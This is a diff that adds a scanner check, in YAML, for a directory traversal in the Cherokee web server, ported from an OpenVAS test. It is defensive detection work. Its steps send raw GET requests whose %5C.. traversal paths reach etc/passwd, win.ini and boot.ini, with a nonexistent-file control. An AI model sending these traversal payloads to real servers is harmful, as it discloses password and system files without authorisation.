@@ -1,0 +1,89 @@
+# Cherokee web server — directory traversal through a backslash-encoded path (0.5.4 and earlier)
+#
+# Cherokee does not sanitise "%5C" (an encoded backslash) in the URL path, so /%5C../%5C../... climbs out of the
+# document root and reads any file the server can read.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests sent verbatim over a raw socket, since an HTTP client
+# would rewrite the path):
+#   1. Control: the traversal path to /etc/<random> (a file that does not exist) must not return a passwd line or
+#      an ini section; an unanswered control withholds the finding.
+#   2. The traversal path to etc/passwd (and windows/win.ini, boot.ini): a root entry or an ini section is the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_cherokee_40831.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control, so a server answering any such path with a canned file
+# is not reported.
+uid: bc0ae6a9-3fe5-464e-b47f-c248ed0edf6c
+name: "Cherokee backslash-encoded directory traversal"
+description: |
+  Detects the directory traversal in Cherokee 0.5.4 and earlier, where a path made of %5C.. segments escapes the
+  document root.
+
+  The test requests a file that does not exist through the traversal path as a control, then etc/passwd,
+  windows/win.ini and boot.ini. The finding is reported when only the real files return their content
+  (a root entry, the [fonts] section or the [boot loader] section). The test only reads files.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [cherokee, directory-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: rand
+    action: script
+    store_as: rnd
+    code: |
+      "noctis" + rand_hex(8)
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C../etc/{{rnd}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    send: "GET /%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: read-ini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    send: "GET /%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ini
+
+  - id: read-boot
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    send: "GET /%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C..//%5C../boot.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: boot
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    code: |
+      let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
+      let hit = |r| { ereg("root:.*:0:0", body.call(r)) || stridx(body.call(r), "[fonts]") >= 0 || stridx(body.call(r), "[boot loader]") >= 0 };
+      #{ ok: (hit.call(pw) || hit.call(ini) || hit.call(boot)) && !hit.call(ctl) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Cherokee backslash-encoded directory traversal"
+        description: "A request whose path is made of %5C.. segments returned the content of a local file (root entry of /etc/passwd, [fonts] section of win.ini or [boot loader] section of boot.ini), and a file that does not exist returned nothing: any file readable by the server can be disclosed."
+        remediation: "Upgrade Cherokee to a release later than 0.5.4."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "A request through the %5C.. traversal path on port {{port}} returned the content of a system file (etc/passwd, windows/win.ini or boot.ini); a nonexistent file did not"
+      stop: true
